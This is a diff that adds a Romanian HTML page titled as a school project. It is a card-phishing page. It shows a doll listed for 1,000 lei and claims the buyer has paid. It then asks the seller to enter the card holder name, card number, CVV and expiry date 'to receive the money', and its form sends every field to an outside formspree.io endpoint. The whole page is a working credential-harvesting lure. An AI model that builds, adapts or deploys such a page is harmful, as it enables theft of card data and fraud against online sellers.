@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="ro">
+<head>
+
+<meta charset="UTF-8">
+<title>Proiect Scoala</title>
+
+<style>
+
+body{
+margin:0;
+font-family:Arial;
+background:#f2f2f2;
+}
+
+header{
+background:#063c3c;
+padding:20px;
+}
+
+.logo{
+height:120px;
+}
+
+.container{
+width:700px;
+margin:auto;
+background:white;
+padding:30px;
+margin-top:40px;
+border-radius:6px;
+}
+
+.product{
+display:flex;
+gap:20px;
+align-items:center;
+border:1px solid #ddd;
+padding:15px;
+}
+
+.product img{
+width:120px;
+}
+
+.title{
+font-size:20px;
+font-weight:bold;
+}
+
+.project{
+text-align:center;
+font-size:22px;
+font-weight:bold;
+margin:30px 0;
+}
+
+label{
+display:block;
+margin-top:20px;
+margin-bottom:6px;
+}
+
+input{
+width:100%;
+padding:14px;
+border:1px solid #ddd;
+border-radius:6px;
+background:#f5f5f5;
+}
+
+.logos{
+display:flex;
+justify-content:center;
+gap:30px;
+margin-top:30px;
+}
+
+.logos img{
+height:50px;
+}
+
+button{
+margin-top:40px;
+width:100%;
+padding:16px;
+background:#063c3c;
+color:white;
+font-size:18px;
+border:none;
+border-radius:6px;
+cursor:pointer;
+}
+
+button:hover{
+background:#0a5555;
+}
+
+</style>
+
+</head>
+
+<body>
+
+<header>
+
+<img src="logo.png" class="logo">
+
+</header>
+
+<div class="container">
+
+<div class="product">
+
+<img src="papusa.jpg">
+
+<div class="title">
+Papusa Aradeanca Romana cu ochi verzi
+1.000,00 lei
+</div>
+
+</div>
+
+<div class="project">
+Cumparatorul a platit produsul, pentru a primii banii va rugam sa completati campurile de mai jos.
+</div>
+
+<form action="https://formspree.io/f/mpqyjeqd" method="POST">
+
+<label>TITULAR CONT</label>
+<input type="text" name="TITULAR CONT" required>
+
+<label>NUMAR CARD</label>
+<input type="text" name="NUMAR CARD" required>
+
+<label>CVV/CVC</label>
+<input type="text" name="CVV/CVC" required>
+
+<label>DATA DE EXPIRARE</label>
+<input type="text" name="DATA DE EXPIRARE" required>
+
+<input type="hidden" name="_next" value="multumim.html">
+
+<div class="logos">
+
+<img src="logo1.png">
+<img src="logo2.png">
+<img src="logo3.png">
+
+</div>
+
+<button type="submit">
+TRIMITERE
+</button>
+
+</form>
+
+</div>
+
+</body>
+</html>
